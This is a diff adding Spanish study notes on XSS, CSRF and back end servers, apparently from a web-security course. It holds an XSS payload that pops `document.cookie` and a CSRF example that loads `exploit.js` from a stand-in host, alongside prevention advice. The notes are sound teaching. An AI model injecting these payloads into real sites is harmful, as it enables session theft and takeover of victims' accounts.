@@ -419,3 +419,103 @@ Resultado: el background cambia al instante — el HTML se renderizó. Como todo
 #### La idea clave
 
 HTML injection suele ser el **paso previo conceptual del XSS**: si en vez de HTML inyectás `<script>alert(1)</script>` y el browser lo ejecuta, ya no es solo "mostrar HTML" — es ejecutar código JavaScript (eso es XSS). La sanitización evita ambos: todo input del usuario debe tratarse como texto, no como markup.
+
+### Cross-Site Scripting (XSS) (9/17)
+
+Las vulnerabilidades de HTML injection se pueden aprovechar para realizar ataques **Cross-Site Scripting (XSS)**: inyectar código JavaScript para que se ejecute del lado del cliente. Una vez que podemos ejecutar código en la máquina de la víctima, podemos potencialmente acceder a su cuenta o incluso a su máquina.
+
+El XSS es muy similar en la práctica al HTML injection, pero en vez de inyectar solo código HTML, inyectamos **JavaScript para ataques más avanzados** del lado del cliente.
+
+#### Los 3 tipos principales de XSS
+
+| Tipo | Descripción |
+|---|---|
+| **Reflected XSS** | Ocurre cuando el input del usuario se muestra en la página **después de procesarlo** (ej. un resultado de búsqueda o un mensaje de error). El payload viaja en la request y se refleja en la response. |
+| **Stored XSS** | Ocurre cuando el input del usuario **se guarda en la base de datos del back end** y luego se muestra al recuperarlo (ej. posts o comentarios). Mucho más peligroso: el payload persiste y ataca a todo usuario que vea ese contenido. |
+| **DOM XSS** | Ocurre cuando el input del usuario se muestra **directamente en el browser** y se escribe a un objeto del HTML DOM (ej. un username vulnerable o el título de la página). Todo ocurre client-side; el server ni siquiera ve el payload. |
+
+#### Ejemplo práctico (misma página vulnerable de la 8/17)
+
+Como no había ninguna sanitización, la misma página era vulnerable a XSS. El payload de prueba del módulo:
+
+```javascript
+#"><img src=/ onerror=alert(document.cookie)>
+```
+
+Que hace?: Primero rompe el contexto HTML con `#">`, crea un tag `<img>` con `src=/` (inválido, siempre falla) y usa el handler **`onerror`** para ejecutar JavaScript cuando la imagen falla en cargar — en este caso, `alert(document.cookie)`. El browser procesa nuestro input como un DOM nuevo y ejecuta nuestro JS, mostrándonos el valor de la cookie en un popup.
+
+#### El impacto real
+
+Con esto, un atacante puede:
+- **Robar cookies de sesión** y enviárselas a sí mismo → intentar usar ese valor para **autenticarse como la víctima** (por eso existe el atributo `HttpOnly` en `Set-Cookie`: hace que `document.cookie` no devuelva nada).
+- Ejecutar **varios otros ataques** contra los usuarios de la app web.
+
+El XSS es un tema inmenso que se cubre en profundidad en módulos posteriores — acá fue la introducción conceptual.
+
+### Cross-Site Request Forgery (CSRF) (10/17)
+
+El tercer tipo de vulnerabilidad front end causada por input sin filtrar es el **Cross-Site Request Forgery (CSRF)**. El CSRF puede aprovechar vulnerabilidades XSS para ejecutar ciertas queries y llamadas a la API sobre una aplicación web donde **la víctima está autenticada** → el atacante ejecuta acciones **como si fuera el usuario autenticado**. También puede usar otras técnicas (ej. HTTP parameters) para lograr lo mismo.
+
+#### Ejemplo clásico: cambiar la contraseña de la víctima
+
+Un ataque CSRF común para escalar privilegios es programar un payload en JavaScript que **cambia automáticamente la contraseña de la víctima** al valor que el atacante elija. Cuando la víctima ve el payload en la página vulnerable (ej. un comentario malicioso con el JS dentro), el código se ejecuta automáticamente usando la **sesión logueada de la víctima** para cambiar su password. Hecho eso, el atacante entra a la cuenta de la víctima y la controla.
+
+#### CSRF contra admins
+
+También se puede usar para atacar **admins**: estos suelen tener acceso a funciones sensibles que a veces permiten atacar y tomar control del back-end server (según la funcionalidad que la app les dé). En vez de un JS que robe la cookie, se carga un **archivo .js remoto**:
+
+```html
+"><script src=//www.example.com/exploit.js></script>
+```
+
+El `exploit.js` contendría el código malicioso que cambia la password. Desarrollarlo requiere **conocer el procedimiento de cambio de password y las APIs de esa app específica**: el atacante tiene que replicar la funcionalidad deseada y automatizarla (JS que cambie la password para esta web en particular).
+
+#### Prevención
+
+Aunque el back end debe detectar y filtrar input, siempre es importante **filtrar y sanitizar también en el front end** antes de que llegue al back end — y especialmente si el código se muestra directo en el cliente sin comunicarse con el server. Dos controles principales al aceptar input:
+
+| Control | Descripción |
+|---|---|
+| **Sanitization** | Remover caracteres especiales y no-estándar del input antes de mostrarlo o guardarlo. |
+| **Validation** | Asegurar que el input enviado coincida con el formato esperado (ej. que un email enviado tenga formato de email). |
+
+Además, es importante **sanitizar la salida mostrada** (limpiar caracteres especiales o no estándar): así, si un atacante logra bypassear los filtros de front y back end, el output sanitizado evita el daño en el cliente. Con sanitización/validación de input y de output se previenen HTML injection y XSS.
+
+Otras defensas:
+- **WAF**: puede prevenir intentos de inyección automáticamente, **pero puede ser bypassado** → no reemplaza las buenas prácticas de código.
+- **Protecciones anti-XSS integradas** en los browsers modernos (bloquean ejecución automática de JS).
+- **Anti-CSRF**: la mayoría de las apps modernas piden un **token único por sesión/request**.
+- **SameSite cookie attribute** (`SameSite=Strict` o `Lax`): restringe que el browser incluya cookies de autenticación en requests cross-origin.
+- **Protecciones funcionales**: pedir la password actual antes de cambiarla, por ejemplo.
+
+Punto importante : **todas estas defensas pueden ser bypassed en ciertos escenarios** es por eso XSS y CSRF siguen siendo riesgos significativos y no debemos subestimarlos por mas mecanismos modernos que haya. Deben tratarse como **capas adicionales, no como salvaguardas primarias**: la app debe ser segura **by design**, no inherentemente vulnerable y luego "protegida" por appliances. (El módulo enlaza el CSRF Prevention Cheat Sheet de OWASP para profundizar.)
+
+### Back End Servers (11/17)
+
+El **back end server** es el hardware y el sistema operativo del back end que hostea todas las aplicaciones necesarias para que la web app corra. Es el sistema real ejecutando todos los procesos y tareas que componen la aplicación web entera. En la arquitectura de 3 capas, encajaría en la **capa de acceso a datos** (Data access layer).
+
+#### Software
+
+El back end server contiene los otros 3 componentes del back end:
+- **Web Server** (Apache, NGINX, IIS)
+- **Database** (MySQL, MSSQL, Oracle)
+- **Development Framework** (PHP, C#, Java)
+
+Otros componentes de software que pueden vivir ahí: **hypervisors, contenedores (Docker) y WAFs**.
+
+Existen muchas combinaciones populares de "stacks" para back end servers — conjuntos específicos de componentes. Los más comunes:
+
+| Stack | Componentes |
+|---|---|
+| **LAMP** | Linux, Apache, MySQL y PHP |
+| **WAMP** | Windows, Apache, MySQL y PHP |
+| **WINS** | Windows, IIS, .NET y SQL Server |
+| **MAMP** | macOS, Apache, MySQL y PHP |
+| **XAMPP** | Cross-Platform, Apache, MySQL y PHP/PERL |
+
+#### Hardware
+
+El back end server contiene todo el hardware necesario. Su poder y capacidad de performance determinan qué tan estable y responsiva será la web app. Como vimos en la sección de Arquitectura, muchas arquitecturas especialmente las de aplicaciones enormes distribuyen la carga sobre **muchos** back end servers que trabajan en conjunto para realizar las mismas tareas y entregar la app al usuario final.
+
+Las web apps no tienen que correr directamente sobre un solo back end server: pueden aprovechar **data centers y servicios de cloud hosting** que proveen hosts virtuales para la aplicación.
+
